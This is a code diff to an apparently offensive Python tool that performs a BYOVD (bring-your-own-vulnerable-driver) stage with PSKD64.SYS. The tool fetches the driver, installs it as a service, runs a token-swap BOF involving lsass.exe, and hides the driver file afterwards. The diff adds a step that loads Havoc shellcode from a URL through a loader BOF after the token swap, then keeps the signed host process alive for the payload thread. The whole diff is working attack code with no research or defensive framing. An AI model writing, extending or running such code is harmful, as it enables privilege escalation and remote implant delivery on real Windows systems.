@@ -17,6 +17,7 @@ import hashlib
 import os
 import shutil
 import sys
+import time
 import urllib.request
 from ctypes import wintypes
 
@@ -210,6 +211,23 @@ def run_bof(bof_path, target, source, offsets):
     sys.stdout.flush()
 
 
+def run_payload_bof(bof_path, url):
+    if not os.path.isfile(bof_path):
+        raise RuntimeError(f"Havoc loader BOF not found: {bof_path}")
+    _base, _total, go_addr, _sections = bof_loader.load_bof(bof_path)
+    packed = bof_loader.pack_args(["z:" + url])
+    args_buf = ctypes.create_string_buffer(packed, len(packed))
+    out_buf = ctypes.create_string_buffer(16384)
+    fn_type = ctypes.CFUNCTYPE(None, ctypes.c_void_p, ctypes.c_int, ctypes.c_void_p, ctypes.c_int)
+    fn = fn_type(go_addr)
+    fn(ctypes.addressof(args_buf), len(packed), ctypes.addressof(out_buf), len(out_buf))
+    text = out_buf.value.decode("ascii", "replace")
+    sys.stdout.write(text)
+    if text and not text.endswith("\n"):
+        sys.stdout.write("\n")
+    sys.stdout.flush()
+
+
 def main():
     parser = argparse.ArgumentParser(description="quiet-ledger BYOVD stage (PSKD64.SYS)")
     parser.add_argument("driver_source", help="HTTP(S) URL or local path to PSKD64.SYS")
@@ -220,6 +238,8 @@ def main():
     parser.add_argument("--source", default="lsass.exe")
     parser.add_argument("--sha256", default=DEFAULT_DRIVER_SHA256)
     parser.add_argument("--offsets", help="override offsets: links,token,image")
+    parser.add_argument("--havoc-url", help="optional Havoc shellcode URL to load via loader/load_payload.x64.o after token swap")
+    parser.add_argument("--havoc-bof", default=os.path.join(LOADER_DIR, "load_payload.x64.o"))
     parser.add_argument("--no-cleanup", action="store_true")
     args = parser.parse_args()
 
@@ -233,6 +253,9 @@ def main():
         fetch_driver(args.driver_source, args.stage_path, args.sha256)
         create_and_start_service(args.service, args.stage_path)
         run_bof(args.bof, args.target, args.source, offsets)
+        if args.havoc_url:
+            print(f"[*] loading Havoc shellcode via {args.havoc_bof}: {args.havoc_url}")
+            run_payload_bof(args.havoc_bof, args.havoc_url)
     except Exception as error:
         print(f"[-] {type(error).__name__}: {error}", file=sys.stderr)
         return 1
@@ -242,6 +265,13 @@ def main():
             if os.path.exists(args.stage_path):
                 if kernel32.MoveFileExW(args.stage_path, None, MOVEFILE_DELAY_UNTIL_REBOOT):
                     print("[+] driver file scheduled for delete on reboot")
+    if args.havoc_url:
+        print("[*] holding signed host process for Havoc payload thread")
+        try:
+            while True:
+                time.sleep(3600)
+        except KeyboardInterrupt:
+            pass
     return 0
 
 
